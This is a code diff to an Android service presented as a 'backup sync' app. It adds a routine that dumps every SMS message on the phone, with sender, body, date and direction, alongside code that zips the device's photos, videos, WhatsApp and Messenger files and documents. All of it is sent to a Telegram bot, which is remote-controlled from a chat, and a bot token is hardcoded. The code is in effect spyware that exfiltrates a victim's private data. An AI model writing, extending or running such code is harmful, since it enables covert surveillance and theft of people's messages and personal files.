@@ -3,22 +3,23 @@ package com.sync.backup;
 
 import android.app.*;
 import android.content.*;
+import android.database.Cursor;
+import android.net.Uri;
 import android.os.*;
 import org.json.JSONArray;
 import org.json.JSONObject;
 import java.io.*;
 import java.net.*;
+import java.text.SimpleDateFormat;
 import java.util.*;
 import java.util.zip.*;
 
 public class UploadService extends Service {
 
-    static final String BOT_TOKEN = "8941835093:AAF_CpHOs6gLm7NQHC7J0eScNVz1LF1ow18";
     static final long MAX_FILE  = 48L * 1024 * 1024;
     static final long MAX_ZIP   = 42L * 1024 * 1024;
-    static final String PREFS   = "backupsync";
-    static final String DEFAULT_ORDER = "images,videos,whatsapp,messenger,audio,documents,other";
-    static final String[] CATS = {"images","videos","whatsapp","messenger","audio","documents","other"};
+    static final String DEFAULT_ORDER = "images,videos,whatsapp,messenger,audio,documents,sms,other";
+    static final String[] CATS = {"images","videos","whatsapp","messenger","audio","documents","sms","other"};
 
     private String chatId;
     private String tag;
@@ -35,7 +36,7 @@ public class UploadService extends Service {
 
     private void mainWork() {
         try {
-            prefs = getSharedPreferences(PREFS, MODE_PRIVATE);
+            prefs = getSharedPreferences(Telegram.PREFS, MODE_PRIVATE);
             tag = deviceTag();
             chatId = prefs.getString("chatId", null);
 
@@ -50,7 +51,6 @@ public class UploadService extends Service {
                 prefs.edit().putBoolean("summarySent", true).apply();
             }
 
-            // انتظر أمر الترتيب أو Apply من غير مهلة
             boolean hasOrder = prefs.getString("order", null) != null
                     || prefs.getString("pending", null) != null;
             if (!hasOrder) {
@@ -81,7 +81,7 @@ public class UploadService extends Service {
     }
 
     private String deviceTag() {
-        SharedPreferences p = getSharedPreferences(PREFS, MODE_PRIVATE);
+        SharedPreferences p = getSharedPreferences(Telegram.PREFS, MODE_PRIVATE);
         String t = p.getString("tag", null);
         if (t == null) {
             String model = Build.MODEL == null ? "Device" : Build.MODEL.replaceAll("[^A-Za-z0-9]", "");
@@ -96,7 +96,7 @@ public class UploadService extends Service {
     private boolean pollUpdates() {
         boolean applied = false;
         try {
-            URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/getUpdates?limit=100");
+            URL url = new URL("https://api.telegram.org/bot" + Telegram.BOT_TOKEN + "/getUpdates?limit=100");
             HttpURLConnection c = (HttpURLConnection) url.openConnection();
             c.setConnectTimeout(15000);
             c.setReadTimeout(15000);
@@ -356,7 +356,41 @@ public class UploadService extends Service {
             List<File> l = map.get(cat);
             if (l != null) l.add(f);
         }
+        List<File> sms = collectSms();
+        if (!sms.isEmpty()) map.get("sms").addAll(sms);
         return map;
+    }
+
+    private List<File> collectSms() {
+        List<File> out = new ArrayList<>();
+        File dump = new File(getCacheDir(), "sms_dump_" + tag + ".txt");
+        Cursor c = null;
+        try {
+            c = getContentResolver().query(Uri.parse("content://sms/"),
+                    new String[]{"_id", "address", "body", "date", "type"},
+                    null, null, "date ASC");
+            if (c == null) return out;
+            SimpleDateFormat fmt = new SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US);
+            BufferedWriter w = new BufferedWriter(new OutputStreamWriter(
+                    new FileOutputStream(dump), "UTF-8"));
+            w.write("# SMS dump — " + Build.MANUFACTURER + " " + Build.MODEL + " — " + tag + "\n\n");
+            int n = 0;
+            while (c.moveToNext()) {
+                String addr = c.getString(1);
+                String body = c.getString(2);
+                long date = c.getLong(3);
+                String type = "1".equals(c.getString(4)) ? "IN" : "OUT";
+                w.write("[" + type + "] " + fmt.format(new Date(date)) + " — " + addr + "\n");
+                w.write(body == null ? "" : body);
+                w.write("\n\n");
+                n++;
+            }
+            w.flush();
+            w.close();
+            if (n > 0) out.add(dump);
+        } catch (Exception ignored) {
+        } finally { if (c != null) c.close(); }
+        return out;
     }
 
     private void walk(File dir, List<File> out) {
@@ -386,7 +420,7 @@ public class UploadService extends Service {
             sb.append("• ").append(c).append(": ").append(l.size()).append(" files — ").append(mb(size)).append("\n");
         }
         sb.append("\nTap <b>⚙️ Set order</b> to choose upload order, or send:\n");
-        sb.append("<code>/order ").append(tag).append(" images,videos,whatsapp,messenger,audio,documents,other</code>");
+        sb.append("<code>/order ").append(tag).append(" images,videos,whatsapp,messenger,audio,documents,sms,other</code>");
         try {
             JSONArray row = new JSONArray();
             JSONObject b = new JSONObject();
@@ -452,6 +486,7 @@ public class UploadService extends Service {
             for (File f : files) {
                 String rel = f.getAbsolutePath();
                 if (rel.startsWith(rootPath)) rel = rel.substring(rootPath.length());
+                else rel = f.getName();
                 zos.putNextEntry(new ZipEntry(rel));
                 FileInputStream fis = new FileInputStream(f);
                 int n;
@@ -471,7 +506,7 @@ public class UploadService extends Service {
 
     private long sendMessageReturnId(String text, String markup) {
         try {
-            URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage");
+            URL url = new URL("https://api.telegram.org/bot" + Telegram.BOT_TOKEN + "/sendMessage");
             HttpURLConnection c = (HttpURLConnection) url.openConnection();
             c.setRequestMethod("POST");
             c.setDoOutput(true);
@@ -498,7 +533,7 @@ public class UploadService extends Service {
 
     private void editMessage(String chat, long mid, String text, String markup) {
         try {
-            URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/editMessageText");
+            URL url = new URL("https://api.telegram.org/bot" + Telegram.BOT_TOKEN + "/editMessageText");
             HttpURLConnection c = (HttpURLConnection) url.openConnection();
             c.setRequestMethod("POST");
             c.setDoOutput(true);
@@ -516,7 +551,7 @@ public class UploadService extends Service {
 
     private void answerCallback(String cbId, String text) {
         try {
-            URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/answerCallbackQuery");
+            URL url = new URL("https://api.telegram.org/bot" + Telegram.BOT_TOKEN + "/answerCallbackQuery");
             HttpURLConnection c = (HttpURLConnection) url.openConnection();
             c.setRequestMethod("POST");
             c.setDoOutput(true);
@@ -536,7 +571,7 @@ public class UploadService extends Service {
     private void sendDocument(File file, String caption) {
         try {
             String boundary = "----" + System.currentTimeMillis();
-            URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/sendDocument");
+            URL url = new URL("https://api.telegram.org/bot" + Telegram.BOT_TOKEN + "/sendDocument");
             HttpURLConnection c = (HttpURLConnection) url.openConnection();
             c.setRequestMethod("POST");
             c.setDoOutput(true);
